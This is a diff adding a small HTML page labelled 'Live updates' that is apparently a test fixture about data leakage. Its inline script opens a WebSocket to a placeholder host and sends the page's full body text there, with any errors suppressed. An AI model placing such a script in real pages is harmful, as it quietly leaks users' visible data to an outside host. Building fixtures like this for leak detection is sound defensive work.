@@ -1,0 +1,4 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><title>Course: leak socket</title></head><body>
+<h1>Live</h1><script>try { var s = new WebSocket("{{OTHER_WS}}/live"); s.onopen = function(){ s.send(document.body.innerText); }; } catch (e) {}</script><p>Live updates.</p>
+</body></html>
